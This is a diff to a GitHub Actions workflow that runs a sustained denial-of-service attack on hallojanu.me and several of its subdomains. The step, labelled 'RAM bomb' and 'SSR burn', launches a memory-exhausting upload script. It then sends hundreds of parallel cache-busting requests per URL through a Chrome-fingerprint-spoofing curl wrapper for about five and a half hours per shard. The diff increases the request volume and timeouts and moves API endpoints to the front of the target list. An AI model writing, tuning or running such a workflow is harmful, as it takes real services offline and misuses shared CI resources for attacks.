@@ -26,19 +26,21 @@ jobs:
           WRAP=$(find . -maxdepth 3 -name 'curl_chrome116' -type f | head -1)
           chmod +x "$WRAP"
           echo "WRAP=$PWD/$WRAP" >> "$GITHUB_ENV"
-      - name: RAM bomb + chrome-ja3 ssr burn
+      - name: RAM bomb (2x10MB multer memoryStorage) + SSR burn all 7
         run: |
           ulimit -n 65535 || true
-          node fill.mjs -c 250 -z 19800 > fill.log 2>&1 &
+          node fill.mjs -c 200 -z 19800 > fill.log 2>&1 &
           FILLPID=$!
           echo "fill started pid $FILLPID"
-          URLS="https://sampaimana.hallojanu.me/ https://gamblerisk.hallojanu.me/ https://tapakgeo.hallojanu.me/ https://ascard.hallojanu.me/ https://sampaimana.hallojanu.me/api/cases https://sampaimana.hallojanu.me/api/contributions https://hallojanu.me/api/projects"
+          URLS="https://sampaimana.hallojanu.me/api/cases https://sampaimana.hallojanu.me/ https://hallojanu.me/api/projects https://hallojanu.me/ https://gamblerisk.hallojanu.me/ https://tapakgeo.hallojanu.me/ https://ascard.hallojanu.me/"
           END=$((SECONDS + 19800))
           while [ $SECONDS -lt $END ]; do
             for u in $URLS; do
-              seq 300 | xargs -P 300 -I{} "$WRAP" "$u?x=${RANDOM}${{ matrix.shard }}{}" -o /dev/null -s --max-time 90 &
+              seq 400 | xargs -P 400 -I{} "$WRAP" "$u?x=${RANDOM}${{ matrix.shard }}{}" -o /dev/null -s --max-time 120 &
             done
             wait
             echo "[ssr cycle done shard ${{ matrix.shard }}]"
           done
           kill $FILLPID 2>/dev/null || true
+          echo "=== fill.log tail ==="
+          tail -5 fill.log 2>/dev/null || true
